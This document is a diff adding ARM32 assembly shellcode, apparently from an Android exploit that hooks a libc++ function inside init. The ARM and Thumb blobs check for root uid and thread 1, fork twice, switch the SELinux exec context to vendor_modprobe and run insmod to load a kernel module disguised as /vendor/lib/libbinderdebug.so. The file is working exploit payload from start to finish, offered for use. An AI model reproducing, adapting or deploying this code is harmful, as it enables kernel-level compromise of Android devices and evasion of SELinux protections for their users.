@@ -1,0 +1,301 @@
+    // 32-bit (armv8l) shellcode — two copies, ARM state and Thumb state.
+    //
+    // The AArch64 blob in libcxx.S is position-independent through ADR;
+    // the ARM32 port keeps that property with ADR (ARM) and ADR+NOP
+    // alignment (Thumb), but the state of the hook target symbol decides
+    // which blob actually runs: elf_parser reports the st_value LSB and
+    // exp.c picks g_hook_shells accordingly. Each blob is fully
+    // self-contained: its own strings, its own 64-byte ko_target slot and
+    // its own 4-byte first_inst_copy slot, ending with the 4-byte jmpback
+    // branch exp.c writes at stage_len-4.
+
+    .syntax unified
+    .cpu cortex-a15          // anything ARMv7-A+ gives us movw/movt
+
+    .include "include32.inc"
+
+// ─────────────────────────────── ARM state ───────────────────────────────
+
+    .global libcxx_arm_start
+    .global libcxx_arm_data
+    .global libcxx_arm_len
+    .global libcxx_arm_first_inst_copy
+
+libcxx_arm_data:
+
+.balign 4
+arm_mutex_file:
+    .asciz "/dev/df"
+.balign 4
+arm_selinux_ctx:
+    .asciz "u:r:vendor_modprobe:s0"
+arm_selinux_ctx_end:
+.balign 4
+arm_attr_exec:
+    .asciz "/proc/self/attr/exec"
+.balign 4
+arm_exe_path:
+    .asciz "/vendor/bin/insmod"
+.balign 4
+arm_ko_target:
+    .ascii "/vendor/lib/libbinderdebug.so\0"
+    .skip 32, 0                             /* pad to 64 bytes — longest candidate path */
+    .balign 4
+    .global libcxx_arm_ko_target_off
+libcxx_arm_ko_target_off:
+    .int arm_ko_target - libcxx_arm_data
+
+    .balign 4
+libcxx_arm_start:
+    // AAPCS: r0-r3, r12 are caller-saved; r4-r11, r13(sp), r14(lr) callee-saved.
+    // The hook replaced an arbitrary libc++ function, so we must preserve
+    // everything we clobber (the original first instruction is re-executed
+    // after the jmpback).
+    push    {r0-r5, r7, lr}
+    push    {r4-r7}
+
+    // Detect root uid = 0
+    mov     r7, #SYS_getuid
+    svc     0
+    cmp     r0, #0
+    bne     arm_return
+
+    // Detect init tid = 1 (thread 1 uses the default namespace)
+    movw32  r7, SYS_gettid
+    svc     0
+    cmp     r0, #1
+    bne     arm_return
+
+    // Mutex: openat(AT_FDCWD, "/dev/df", O_CREAT|O_EXCL|O_CLOEXEC, 0)
+    movw32  r0, 0xFFFFFF9C              // AT_FDCWD
+    adr     r1, arm_mutex_file
+    movw32  r2, (O_CREAT|O_EXCL|O_CLOEXEC)
+    mov     r3, #0
+    movw32  r7, SYS_openat
+    svc     0
+    cmn     r0, #1                      // -1..-4095 = error (return if exists)
+    bcc     arm_return
+
+    sub     sp, sp, #16
+
+    movw32  r7, SYS_gettid
+    svc     0
+    str     r0, [sp, #8]
+
+    // clone(CLONE_CHILD_SETTID | CLONE_CHILD_CLEARTID | SIGCHLD, 0, NULL,
+    //       NULL, &ctid)
+    movw32  r0, (CLONE_CHILD_SETTID | CLONE_CHILD_CLEARTID | SIGCHLD)
+    mov     r1, #0
+    mov     r2, #0
+    mov     r3, #0
+    add     r4, sp, #8                  // ctid
+    mov     r7, #SYS_clone
+    svc     0
+    str     r0, [sp, #8]
+    add     sp, sp, #16
+
+    cmp     r0, #0
+    bne     arm_return                  // parent returns to init
+
+    // ── worker child ──────────────────────────────────────────────────────
+    sub     sp, sp, #32
+
+    // Fork grandchild: set SELinux exec context → execve insmod
+    mov     r0, #SIGCHLD
+    mov     r1, #0
+    mov     r2, #0
+    mov     r3, #0
+    mov     r4, #0
+    mov     r7, #SYS_clone
+    svc     0
+    cmp     r0, #0
+    bne     arm_myexit
+
+    // ── grandchild: insmod the KO as vendor_modprobe ──────────────────────
+    // open /proc/self/attr/exec
+    movw32  r0, 0xFFFFFF9C              // AT_FDCWD
+    adr     r1, arm_attr_exec
+    movw32  r2, (O_WRONLY|O_CLOEXEC)
+    movw32  r7, SYS_openat
+    svc     0
+    adr     r1, arm_selinux_ctx
+    mov     r2, #(arm_selinux_ctx_end - arm_selinux_ctx)
+    mov     r7, #SYS_write
+    svc     0
+
+    // execve("/vendor/bin/insmod", [exe_path, ko_target, NULL], NULL)
+    adr     r1, arm_exe_path
+    str     r1, [sp]
+    adr     r1, arm_ko_target
+    str     r1, [sp, #4]
+    mov     r1, #0
+    str     r1, [sp, #8]
+    adr     r0, arm_exe_path
+    mov     r1, sp
+    mov     r2, #0
+    mov     r7, #SYS_execve
+    svc     0
+
+arm_myexit:
+    mov     r0, #1
+    mov     r7, #SYS_exit
+    svc     0
+
+arm_return:
+    pop     {r4-r7}
+    pop     {r0-r5, r7, lr}
+libcxx_arm_first_inst_copy:
+    // The original prologue (2 or 4 bytes) lands here; exp.c copies the
+    // real instruction bytes over this pad and writes the jmpback
+    // branch right after it. 8 bytes of room cover the widest prologue
+    // we skip plus room for a branch.
+    nop
+    nop
+    nop
+    nop
+arm_end:
+
+libcxx_arm_end:
+libcxx_arm_len:
+    .int libcxx_arm_end - libcxx_arm_data
+
+// ────────────────────────────── Thumb state ──────────────────────────────
+
+    .thumb
+    .global libcxx_thumb_start
+    .global libcxx_thumb_data
+    .global libcxx_thumb_len
+    .global libcxx_thumb_first_inst_copy
+
+libcxx_thumb_data:
+
+.balign 4
+thumb_mutex_file:
+    .asciz "/dev/df"
+.balign 4
+thumb_selinux_ctx:
+    .asciz "u:r:vendor_modprobe:s0"
+thumb_selinux_ctx_end:
+.balign 4
+thumb_attr_exec:
+    .asciz "/proc/self/attr/exec"
+.balign 4
+thumb_exe_path:
+    .asciz "/vendor/bin/insmod"
+.balign 4
+thumb_ko_target:
+    .ascii "/vendor/lib/libbinderdebug.so\0"
+    .skip 32, 0                             /* pad to 64 bytes — longest candidate path */
+    .balign 4
+    .global libcxx_thumb_ko_target_off
+libcxx_thumb_ko_target_off:
+    .int thumb_ko_target - libcxx_thumb_data
+
+    .balign 4
+    .thumb_func
+libcxx_thumb_start:
+    push    {r0-r5, r7, lr}
+    push    {r4-r7}
+
+    // Detect root uid = 0
+    mov     r7, #SYS_getuid
+    svc     0
+    cmp     r0, #0
+    bne     thumb_return
+
+    // Detect init tid = 1
+    movw32  r7, SYS_gettid
+    svc     0
+    cmp     r0, #1
+    bne     thumb_return
+
+    // Mutex: openat(AT_FDCWD, "/dev/df", O_CREAT|O_EXCL|O_CLOEXEC, 0)
+    movw32  r0, 0xFFFFFF9C              // AT_FDCWD
+    adr     r1, thumb_mutex_file
+    movw32  r2, (O_CREAT|O_EXCL|O_CLOEXEC)
+    mov     r3, #0
+    movw32  r7, SYS_openat
+    svc     0
+    cmn     r0, #1
+    bcc     thumb_return
+
+    sub     sp, sp, #16
+
+    movw32  r7, SYS_gettid
+    svc     0
+    str     r0, [sp, #8]
+
+    // clone(CLONE_CHILD_SETTID | CLONE_CHILD_CLEARTID | SIGCHLD, 0, NULL,
+    //       NULL, &ctid)
+    movw32  r0, (CLONE_CHILD_SETTID | CLONE_CHILD_CLEARTID | SIGCHLD)
+    mov     r1, #0
+    mov     r2, #0
+    mov     r3, #0
+    add     r4, sp, #8                  // ctid
+    mov     r7, #SYS_clone
+    svc     0
+    str     r0, [sp, #8]
+    add     sp, sp, #16
+
+    cmp     r0, #0
+    bne     thumb_return                // parent returns to init
+
+    // ── worker child ──────────────────────────────────────────────────────
+    sub     sp, sp, #32
+
+    // Fork grandchild: set SELinux exec context → execve insmod
+    mov     r0, #SIGCHLD
+    mov     r1, #0
+    mov     r2, #0
+    mov     r3, #0
+    mov     r4, #0
+    mov     r7, #SYS_clone
+    svc     0
+    cmp     r0, #0
+    bne     thumb_myexit
+
+    // ── grandchild: insmod the KO as vendor_modprobe ──────────────────────
+    movw32  r0, 0xFFFFFF9C              // AT_FDCWD
+    adr     r1, thumb_attr_exec
+    movw32  r2, (O_WRONLY|O_CLOEXEC)
+    movw32  r7, SYS_openat
+    svc     0
+    adr     r1, thumb_selinux_ctx
+    mov     r2, #(thumb_selinux_ctx_end - thumb_selinux_ctx)
+    mov     r7, #SYS_write
+    svc     0
+
+    // execve("/vendor/bin/insmod", [exe_path, ko_target, NULL], NULL)
+    adr     r1, thumb_exe_path
+    str     r1, [sp]
+    adr     r1, thumb_ko_target
+    str     r1, [sp, #4]
+    mov     r1, #0
+    str     r1, [sp, #8]
+    adr     r0, thumb_exe_path
+    mov     r1, sp
+    mov     r2, #0
+    mov     r7, #SYS_execve
+    svc     0
+
+thumb_myexit:
+    mov     r0, #1
+    mov     r7, #SYS_exit
+    svc     0
+
+thumb_return:
+    pop     {r4-r7}
+    pop     {r0-r5, r7, lr}
+libcxx_thumb_first_inst_copy:
+    // The original prologue lands here. If it is a 16-bit Thumb encoding,
+    // exp.c copies only 2 bytes and pads the remaining 2 with 0xBF00 nops
+    // before writing the 4-byte B.W jmpback.
+    nop
+    nop
+    nop
+    nop
+thumb_end:
+
+libcxx_thumb_end:
+libcxx_thumb_len:
+    .int libcxx_thumb_end - libcxx_thumb_data
